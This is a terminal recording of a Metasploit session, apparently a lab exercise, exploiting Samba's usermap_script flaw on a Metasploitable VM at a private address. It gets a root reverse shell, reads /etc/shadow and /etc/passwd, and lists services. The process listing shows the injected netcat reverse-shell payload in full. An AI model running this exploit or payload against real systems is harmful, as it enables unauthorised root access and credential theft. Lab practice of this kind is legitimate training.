@@ -1,0 +1,304 @@
+Script started on 2026-12-07 22:39:44+00:00 [TERM="xterm" TTY="/dev/pts/1" COLUMNS="205" LINES="48"]
+[?2004h]0;root@kali-redteam: /workspace[;94m┌──([1;31mroot㉿kali-redteam[;94m)-[[0;1m/workspace[;94m]
+
+[;94m└─[1;31m#[0m 
+[;94m└─[1;31m#[0m [7mmsfconsole[27m
+[C[C[C[Cmsfconsole
+[?2004l
+Metasploit tip: View advanced module options with advanced
+[*] Starting the Metasploit Framework console.../
+[*] Starting the Metasploit Framework console...-
+[*] Starting the Metasploit Framework console...\
+[*] starting the Metasploit Framework console...|
+[*] STarting the Metasploit Framework console.../
+[*] StArting the Metasploit Framework console...-
+
+                                                  
+[0m[36m[0m                                   ___          ____
+                               ,-""   `.[33m      [37m< HONK >
+                             ,'  _   e [33m)`-._[37m /  ----
+                            /  ,' `-._[33m<.===-'[37m
+                           /  /
+                          /  ;
+              _          /   ;
+ (`._    _.-"" ""--..__,'    |
+ <_  `-""                     \
+  <`-                          :
+   (__   <__.                  ;
+     `-.   '-.__.      _.'    /
+        \      `-.__,-'    _,'
+         `._    ,    /__,-'
+            ""._\__,'[33m< <____[37m
+                 [33m| |  `----.`.
+[37m                 [33m| |        \ `.
+[37m                 [33m; |___      \-``
+[37m                 [33m\   --<
+[37m                  [33m`.`.<
+[37m                    [33m`-'
+[37m
+[0m
+
+       =[ [33mmetasploit v6.5.9-dev[0m                                 ]
++ -- --=[ 2,720 exploits - 1,371 auxiliary - 2,651 payloads     ]
++ -- --=[ 436 post - 57 encoders - 14 nops - 13 evasion         ]
+
+Metasploit Documentation: https://docs.metasploit.com/
+The Metasploit Framework is a Rapid7 Open Source Project
+
+[?1034h[4mmsf[0m [0m> use exploit/multi/samba/usermap_script
+
+[0m[1m[34m[*][0m No payload configured, defaulting to cmd/unix/reverse_netcat
+[4mmsf[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set RHOSTS 172.28.0.10
+
+[0mRHOSTS => 172.28.0.10
+[4mmsf[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set RPORT 445
+
+[0mRPORT => 445
+[4mmsf[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set LHOST 172.28.0.20
+
+[0mLHOST => 172.28.0.20
+[4mmsf[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set LPORT 4444
+
+[0mLPORT => 4444
+[4mmsf[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> exploit
+
+[0m[1m[34m[*][0m Started reverse TCP handler on 172.28.0.20:4444 
+[1m[34m[*][0m Command shell session 1 opened (172.28.0.20:4444 -> 172.28.0.10:35732) at 2026-12-07 22:40:41 +0000
+
+[0mid
+uid=0(root) gid=0(root)
+h whoami
+root
+hostname
+metasploitable
+uname -a
+Linux metasploitable 7.3.6-arch1-2 #1 SMP PREEMPT_DYNAMIC Sat, 28 Nov 2026 21:15:57 +0000 x86_64 GNU/Linux
+cat /etc/issue
+                _                  _       _ _        _     _      ____  
+ _ __ ___   ___| |_ __ _ ___ _ __ | | ___ (_) |_ __ _| |__ | | ___|___ \ 
+| '_ ` _ \ / _ \ __/ _` / __| '_ \| |/ _ \| | __/ _` | '_ \| |/ _ \ __) |
+| | | | | |  __/ || (_| \__ \ |_) | | (_) | | || (_| | |_) | |  __// __/ 
+|_| |_| |_|\___|\__\__,_|___/ .__/|_|\___/|_|\__\__,_|_.__/|_|\___|_____|
+                            |_|                                          
+
+
+Warning: Never expose this VM to an untrusted network!
+
+Contact: msfdev[at]metasploit.com
+
+Login with [REDACTED]/[REDACTED] to get started
+
+
+ls -la /root
+total 80
+drwxr-xr-x 1 root root 4096 Dec  1 03:58 .
+drwxr-xr-x 1 root root 4096 Dec  1 03:58 ..
+-rw------- 1 root root  479 Dec  1 03:58 .Xauthority
+lrwxrwxrwx 1 root root    9 May 14  2012 .bash_history -> /dev/null
+-rw-r--r-- 1 root root 2227 Oct 20  2007 .bashrc
+drwx------ 3 root root 4096 May 20  2012 .config
+drwx------ 2 root root 4096 May 20  2012 .filezilla
+drwxr-xr-x 1 root root 4096 Dec  1 03:58 .fluxbox
+drwx------ 2 root root 4096 May 20  2012 .gconf
+drwx------ 2 root root 4096 May 20  2012 .gconfd
+drwxr-xr-x 2 root root 4096 May 20  2012 .gstreamer-0.10
+drwx------ 4 root root 4096 May 20  2012 .mozilla
+-rw-r--r-- 1 root root  141 Oct 20  2007 .profile
+drwx------ 5 root root 4096 May 20  2012 .purple
+-rwx------ 1 root root    4 May 20  2012 .rhosts
+drwxr-xr-x 2 root root 4096 May 20  2012 .ssh
+drwx------ 1 root root 4096 Dec  1 09:27 .vnc
+drwxr-xr-x 2 root root 4096 May 20  2012 Desktop
+-rwx------ 1 root root  401 May 20  2012 reset_logs.sh
+-rw-r--r-- 1 root root  157 Dec  7 16:52 vnc.log
+cat /etc/shadow
+root:[REDACTED]:14747:0:99999:7:::
+daemon:*:14684:0:99999:7:::
+bin:*:14684:0:99999:7:::
+sys:[REDACTED]:14742:0:99999:7:::
+sync:*:14684:0:99999:7:::
+games:*:14684:0:99999:7:::
+man:*:14684:0:99999:7:::
+lp:*:14684:0:99999:7:::
+mail:*:14684:0:99999:7:::
+news:*:14684:0:99999:7:::
+uucp:*:14684:0:99999:7:::
+proxy:*:14684:0:99999:7:::
+www-data:*:14684:0:99999:7:::
+backup:*:14684:0:99999:7:::
+list:*:14684:0:99999:7:::
+irc:*:14684:0:99999:7:::
+gnats:*:14684:0:99999:7:::
+nobody:*:14684:0:99999:7:::
+libuuid:!:14684:0:99999:7:::
+dhcp:*:14684:0:99999:7:::
+syslog:*:14684:0:99999:7:::
+klog:[REDACTED]:14742:0:99999:7:::
+sshd:*:14684:0:99999:7:::
+msfadmin:[REDACTED]:14684:0:99999:7:::
+bind:*:14685:0:99999:7:::
+postfix:*:14685:0:99999:7:::
+ftp:*:14685:0:99999:7:::
+postgres:[REDACTED]:14685:0:99999:7:::
+mysql:!:14685:0:99999:7:::
+tomcat55:*:14691:0:99999:7:::
+distccd:*:14698:0:99999:7:::
+user:[REDACTED]:14699:0:99999:7:::
+service:[REDACTED]:14715:0:99999:7:::
+telnetd:*:14715:0:99999:7:::
+proftpd:!:14727:0:99999:7:::
+statd:*:15474:0:99999:7:::
+snmp:*:15480:0:99999:7:::
+cat /etc/passwd
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/bin/sh
+bin:x:2:2:bin:/bin:/bin/sh
+sys:x:3:3:sys:/dev:/bin/sh
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/bin/sh
+man:x:6:12:man:/var/cache/man:/bin/sh
+lp:x:7:7:lp:/var/spool/lpd:/bin/sh
+mail:x:8:8:mail:/var/mail:/bin/sh
+news:x:9:9:news:/var/spool/news:/bin/sh
+uucp:x:10:10:uucp:/var/spool/uucp:/bin/sh
+proxy:x:13:13:proxy:/bin:/bin/sh
+www-data:x:33:33:www-data:/var/www:/bin/sh
+backup:x:34:34:backup:/var/backups:/bin/sh
+list:x:38:38:Mailing List Manager:/var/list:/bin/sh
+irc:x:39:39:ircd:/var/run/ircd:/bin/sh
+gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/bin/sh
+nobody:x:65534:65534:nobody:/nonexistent:/bin/sh
+libuuid:x:100:101::/var/lib/libuuid:/bin/sh
+dhcp:x:101:102::/nonexistent:/bin/false
+syslog:x:102:103::/home/syslog:/bin/false
+klog:x:103:104::/home/klog:/bin/false
+sshd:x:104:65534::/var/run/sshd:/usr/sbin/nologin
+msfadmin:x:1000:1000:msfadmin,,,:/home/msfadmin:/bin/bash
+bind:x:105:113::/var/cache/bind:/bin/false
+postfix:x:106:115::/var/spool/postfix:/bin/false
+ftp:x:107:65534::/home/ftp:/bin/false
+postgres:x:108:117:PostgreSQL administrator,,,:/var/lib/postgresql:/bin/bash
+mysql:x:109:118:MySQL Server,,,:/var/lib/mysql:/bin/false
+tomcat55:x:110:65534::/usr/share/tomcat5.5:/bin/false
+distccd:x:111:65534::/:/bin/false
+user:x:1001:1001:just a user,111,,:/home/user:/bin/bash
+service:x:1002:1002:,,,:/home/service:/bin/bash
+telnetd:x:112:120::/nonexistent:/bin/false
+proftpd:x:113:65534::/var/run/proftpd:/bin/false
+statd:x:114:65534::/var/lib/nfs:/bin/false
+snmp:x:115:65534::/var/lib/snmp:/bin/false
+ps aux
+USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
+root           1  0.0  0.0   2800  2136 pts/0    Ss+  16:52   0:00 sh -c /bin/services.sh && tail -f /dev/null
+root          41  0.0  0.0  10676  3720 ?        Ss   16:52   0:00 /usr/sbin/apache2 -k start
+www-data      43  0.0  0.0  10676  3116 ?        S    16:52   0:00 /usr/sbin/apache2 -k start
+www-data      45  0.0  0.0  10676  3112 ?        S    16:52   0:00 /usr/sbin/apache2 -k start
+www-data      46  0.0  0.0  10676  3116 ?        S    16:52   0:00 /usr/sbin/apache2 -k start
+www-data      47  0.0  0.0  10676  3116 ?        S    16:52   0:00 /usr/sbin/apache2 -k start
+www-data      48  0.0  0.0  10676  3116 ?        S    16:52   0:00 /usr/sbin/apache2 -k start
+daemon        77  0.0  0.0   2064  1160 ?        Ss   16:52   0:00 /usr/sbin/atd
+root         108  0.0  0.0   2184  1888 ?        Ss   16:52   0:00 /usr/sbin/cron
+daemon       131  0.0  0.0   2396  1112 ?        SNs  16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       132  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+root         185  0.0  0.0   2848  2316 pts/0    S+   16:52   0:00 /bin/sh /usr/bin/mysqld_safe
+mysql        227  0.0  0.0 127640 26456 pts/0    Sl+  16:52   0:00 /usr/sbin/mysqld --basedir=/usr --datadir=/var/lib/mysql --user=mysql --pid-file=/var/run/mysqld/mysqld.pid --skip-external-locking --port=3306 --socket=/var/run/mysqld/mysqld.sock
+root         228  0.0  0.0   1780  1192 pts/0    S+   16:52   0:00 logger -p daemon.err -t mysqld_safe -i -t mysqld
+daemon       239  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       416  0.0  0.0   1916  1256 ?        Ss   16:52   0:00 /sbin/portmap
+daemon       421  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+root         504  0.0  0.0   5492  2968 ?        Ss   16:52   0:00 /usr/lib/postfix/master
+postfix      510  0.0  0.0   5500  3004 ?        S    16:52   0:00 pickup -l -t fifo -u -c
+postfix      511  0.0  0.0   5540  3028 ?        S    16:52   0:00 qmgr -l -t fifo -u
+postgres     548  0.0  0.0  41420  8608 ?        S    16:52   0:00 /usr/lib/postgresql/8.3/bin/postgres -D /var/lib/postgresql/8.3/main -c config_file=/etc/postgresql/8.3/main/postgresql.conf
+postgres     550  0.0  0.0  41420  3912 ?        Ss   16:52   0:00 postgres: writer process                                                                                                    
+postgres     551  0.0  0.0  41420  3692 ?        Ss   16:52   0:00 postgres: wal writer process                                                                                                
+postgres     552  0.0  0.0  41420  3872 ?        Ss   16:52   0:00 postgres: autovacuum launcher process                                                                                       
+postgres     553  0.0  0.0  12740  3332 ?        Ss   16:52   0:00 postgres: stats collector process                                                                                           
+daemon       555  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       559  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+proftpd      600  0.0  0.0  10028  2848 ?        Ss   16:52   0:00 proftpd: (accepting connections)
+root         661  0.0  0.0   5468  2692 ?        Ss   16:52   0:00 /usr/sbin/nmbd -D
+root         663  0.0  0.0   7804  3552 ?        Ss   16:52   0:00 /usr/sbin/smbd -D
+root         678  0.0  0.0   7804  2332 ?        S    16:52   0:00 /usr/sbin/smbd -D
+snmp         687  0.0  0.0   8708  6048 ?        S    16:52   0:00 /usr/sbin/snmpd -Lsd -Lf /dev/null -u snmp -I -smux -p /var/run/snmpd.pid 127.0.0.1
+root         719  0.0  0.0   5392  3112 ?        Ss   16:52   0:00 /usr/sbin/sshd
+syslog       769  0.0  0.0   2016  1428 ?        Ss   16:52   0:00 /sbin/syslogd -u syslog
+root         867  0.0  0.0   2504  1736 ?        Ss   16:52   0:00 /usr/sbin/xinetd -pidfile /var/run/xinetd.pid -stayalive -inetd_compat
+root         918  0.0  0.0  66424 30076 pts/0    Sl+  16:52   0:00 /usr/bin/rmiregistry
+root         922  0.2  0.0  12288  5280 pts/0    Sl+  16:52   0:06 ruby /usr/sbin/druby_timeserver.rb
+root         925  0.0  0.0   1948  1224 pts/0    S+   16:52   0:00 tail -f /dev/null
+root         930  0.0  0.0   8620  3816 pts/0    S+   16:52   0:00 /usr/bin/unrealircd
+daemon       934  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       935  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       936  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       937  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       938  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       939  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       940  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       941  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       942  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       943  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       944  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       945  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       946  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       947  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       948  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       949  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+daemon       950  0.0  0.0   2396   728 ?        SN   16:52   0:00 distccd --daemon --user daemon --allow 0.0.0.0/0
+root        1119  0.0  0.0   8008  4196 ?        S    17:40   0:00 /usr/sbin/smbd -D
+root        1120  0.0  0.0   2800  2196 ?        S    17:40   0:00 sh -c /etc/samba/scripts/mapusers.sh "/=`nohup mkfifo /tmp/dygq; nc 172.28.0.20 4444 0</tmp/dygq | /bin/sh >/tmp/dygq 2>&1; rm /tmp/dygq`"
+root        1121  0.0  0.0   2808  1652 ?        S    17:40   0:00 sh -c /etc/samba/scripts/mapusers.sh "/=`nohup mkfifo /tmp/dygq; nc 172.28.0.20 4444 0</tmp/dygq | /bin/sh >/tmp/dygq 2>&1; rm /tmp/dygq`"
+root        1123  0.0  0.0   1832  1396 ?        S    17:40   0:00 nc 172.28.0.20 4444
+root        1124  0.0  0.0   2800  2216 ?        S    17:40   0:00 /bin/sh
+root        1134  0.0  0.0   2444  1608 ?        R    17:42   0:00 ps aux
+netstat -tulpn 2>/dev/null || ss -tulpn
+Active Internet connections (only servers)
+Proto Recv-Q Send-Q Local Address           Foreign Address         State       PID/Program name
+tcp        0      0 0.0.0.0:8787            0.0.0.0:*               LISTEN      922/ruby        
+tcp        0      0 0.0.0.0:45509           0.0.0.0:*               LISTEN      918/rmiregistry 
+tcp        0      0 0.0.0.0:1524            0.0.0.0:*               LISTEN      867/xinetd      
+tcp        0      0 0.0.0.0:1099            0.0.0.0:*               LISTEN      918/rmiregistry 
+tcp        0      0 127.0.0.11:32771        0.0.0.0:*               LISTEN      -               
+tcp        0      0 0.0.0.0:514             0.0.0.0:*               LISTEN      867/xinetd      
+tcp        0      0 0.0.0.0:512             0.0.0.0:*               LISTEN      867/xinetd      
+tcp        0      0 0.0.0.0:513             0.0.0.0:*               LISTEN      867/xinetd      
+tcp        0      0 0.0.0.0:445             0.0.0.0:*               LISTEN      663/smbd        
+tcp        0      0 0.0.0.0:139             0.0.0.0:*               LISTEN      663/smbd        
+tcp        0      0 0.0.0.0:23              0.0.0.0:*               LISTEN      867/xinetd      
+tcp        0      0 0.0.0.0:21              0.0.0.0:*               LISTEN      867/xinetd      
+tcp        0      0 0.0.0.0:25              0.0.0.0:*               LISTEN      -               
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN      41/apache2      
+tcp        0      0 0.0.0.0:111             0.0.0.0:*               LISTEN      -               
+tcp        0      0 0.0.0.0:3306            0.0.0.0:*               LISTEN      -               
+tcp        0      0 0.0.0.0:5432            0.0.0.0:*               LISTEN      -               
+tcp        0      0 0.0.0.0:6667            0.0.0.0:*               LISTEN      930/unrealircd  
+tcp        0      0 0.0.0.0:6697            0.0.0.0:*               LISTEN      930/unrealircd  
+tcp6       0      0 :::22                   :::*                    LISTEN      719/sshd        
+tcp6       0      0 :::3632                 :::*                    LISTEN      -               
+tcp6       0      0 :::2121                 :::*                    LISTEN      -               
+tcp6       0      0 :::5432                 :::*                    LISTEN      -               
+udp        0      0 127.0.0.11:53543        0.0.0.0:*                           -               
+udp        0      0 0.0.0.0:69              0.0.0.0:*                           867/xinetd      
+udp        0      0 0.0.0.0:111             0.0.0.0:*                           -               
+udp        0      0 172.28.0.10:137         0.0.0.0:*                           661/nmbd        
+udp        0      0 0.0.0.0:137             0.0.0.0:*                           661/nmbd        
+udp        0      0 172.28.0.10:138         0.0.0.0:*                           661/nmbd        
+udp        0      0 0.0.0.0:138             0.0.0.0:*                           661/nmbd        
+udp        0      0 127.0.0.1:161           0.0.0.0:*                           -               
+udp        0      0 127.0.0.1:34348         0.0.0.0:*                           1119/smbd       
+exit
+exit
+[1m[34m[*][0m 172.28.0.10 - Command shell session 1 closed.
+[4mmsf[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> 1[Kexit
+
+[0m
+[?2004h]0;root@kali-redteam: /workspace[;94m┌──([1;31mroot㉿kali-redteam[;94m)-[[0;1m/workspace[;94m]
+
+[;94m└─[1;31m#[0m 
+[;94m└─[1;31m#[0m e
+[;94m└─[1;31m#[0m [Cx
+[;94m└─[1;31m#[0m [C[Cit
+[?2004l
+exit
+
+Script done on 2026-12-07 22:42:22+00:00 [COMMAND_EXIT_CODE="0"]
